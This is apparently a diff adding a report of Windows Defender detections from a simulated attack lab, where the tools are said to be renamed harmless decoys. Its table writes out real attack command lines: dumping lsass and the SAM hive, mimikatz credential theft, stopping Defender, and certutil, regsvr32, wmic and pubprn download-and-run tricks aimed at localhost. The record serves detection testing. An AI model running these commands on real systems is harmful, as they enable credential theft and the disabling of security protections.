@@ -1,0 +1,20 @@
+﻿WINDOWS DEFENDER ALSO REACTED TO THE SIMULATED ATTACKS
+The simulated attacks are harmless: risky tools are renamed copies of whoami.exe and every persistence change is removed right after.
+Defender recognised the attack-like command lines and blocked them, listed below (screenshot: windows_defender_flagged_simulated_attacks.png).
+
+Time             Threat                              Blocked Trigger                                                                                                                         
+----             ------                              ------- -------                                                                                                                         
+2026-12-12 14:42 HackTool:Win32/DumpLsass.E             True %USERPROFILE%\TitanSimLab\decoys\procdump.exe -accepteula -ma lsass.exe C:\TitanSimLab\files\TSIM0095.dmp                       
+2026-12-12 14:39 HackTool:Win32/Mimikatz.I              True %USERPROFILE%\TitanSimLab\decoys\mimikatz.exe privilege::debug sekurlsa::logonpasswords exit TSIM0094                           
+2026-12-12 14:55 Trojan:PowerShell/Mimikatz.A           True C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NoProfile -Command Write-Output 'Invoke-Mimikatz -DumpCreds' TSIM0104
+2026-12-12 14:40 Trojan:Win32/Ceprolad.A                True C:\Windows\System32\certutil.exe -urlcache -split -f http://127.0.0.1:9/TSIM0031.exe C:\TitanSimLab\files\TSIM0031.exe          
+2026-12-12 15:48 Trojan:Win32/MpTamperSrvDisableAV.H    True %USERPROFILE%\TitanSimLab\decoys\net.exe stop WinDefend TSIM0074                                                                
+2026-12-12 14:40 Trojan:Win32/Powemet.A!attk            True C:\Windows\System32\regsvr32.exe /s /n /u /i:http://127.0.0.1:9/TSIM0037.sct scrobj.dll                                         
+2026-12-12 14:52 Trojan:Win32/Powessere.G               True %USERPROFILE%\TitanSimLab\decoys\rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";alert('TSIM0038')                     
+2026-12-12 15:24 Trojan:Win32/RegistryExfil.A           True %USERPROFILE%\TitanSimLab\decoys\reg.exe save HKLM\SAM C:\TitanSimLab\files\TSIM0096.sam                                        
+2026-12-12 14:40 Trojan:Win32/Squibda.A                 True %USERPROFILE%\TitanSimLab\decoys\wmic.exe process get brief /format:http://127.0.0.1:9/TSIM0044.xsl                             
+2026-12-12 15:48 TrojanDownloader:Win32/Bumoru.A        True C:\Windows\System32\cscript.exe //B C:\Windows\System32\pubprn.vbs 127.0.0.1 script:http://127.0.0.1:9/TSIM0059.sct             
+2026-12-12 14:55 Virus:DOS/EICAR_Test_File              True %USERPROFILE%\TitanSimLab\Downloads\invoice_TSIM0122.exe                                                                        
+
+
+
